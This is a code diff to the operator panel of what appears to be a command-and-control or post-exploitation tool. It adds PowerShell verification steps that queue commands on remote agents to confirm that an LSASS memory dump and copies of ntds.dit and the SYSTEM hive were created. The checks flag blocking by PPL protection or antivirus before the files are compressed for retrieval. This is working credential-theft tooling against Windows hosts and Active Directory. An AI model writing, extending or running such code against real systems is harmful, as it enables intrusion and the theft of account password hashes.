@@ -673,6 +673,15 @@ export function AgentsPanel() {
                   throw new Error(`Dump command failed: ${dumpResult.result || "unknown"}`);
                 }
 
+                // Step 3b: Verify dump file was actually created and has reasonable size
+                const verifyCmd = `if(!(Test-Path '${dumpPath}')){throw 'Dump file not created - LSASS may be PPL-protected or blocked by AV'};$sz=(Get-Item '${dumpPath}').Length;if($sz -lt 1MB){throw "Dump file too small ($sz bytes) - may be corrupt or blocked"};$sz`;
+                const verifyJob = await client.enqueue(agent.id, verifyCmd);
+                const verifyResult = await waitForJob(verifyJob.id, jobTimeout);
+                if (verifyResult.ok === false) {
+                  throw new Error(`Dump verification failed: ${verifyResult.result || "unknown"}`);
+                }
+                addToast(`LSASS dump: ${(parseInt(verifyResult.result || "0", 10) / (1024 * 1024)).toFixed(0)} MB on disk`, "info");
+
                 // Step 4: Compress minidump (300MB -> ~30-60MB)
                 addToast("LSASS dump: compressing...", "info");
                 const gzJob = await client.enqueue(agent.id, buildGzipCommand(dumpPath, gzPath));
@@ -773,6 +782,15 @@ export function AgentsPanel() {
                 if (dumpResult.ok === false) {
                   throw new Error(`Dump failed: ${dumpResult.result || "unknown"}`);
                 }
+
+                // Step 2b: Verify both files were created
+                const ntdsVerifyCmd = `$n=(Get-Item '${tempPaths.ntds}' -ErrorAction Stop).Length;$s=(Get-Item '${tempPaths.system}' -ErrorAction Stop).Length;if($n -lt 1MB){throw "ntds.dit too small ($n bytes)"};if($s -lt 1KB){throw "SYSTEM hive too small ($s bytes)"};"ntds.dit=$n SYSTEM=$s"`;
+                const ntdsVerifyJob = await client.enqueue(agent.id, ntdsVerifyCmd);
+                const ntdsVerifyResult = await waitForJob(ntdsVerifyJob.id, jobTimeout);
+                if (ntdsVerifyResult.ok === false) {
+                  throw new Error(`NTDS file verification failed: ${ntdsVerifyResult.result || "files may not have been copied from shadow"}`);
+                }
+                addToast(`NTDS dump: files copied (${ntdsVerifyResult.result})`, "info");
 
                 // Step 3: Compress both files
                 addToast("NTDS dump: compressing...", "info");
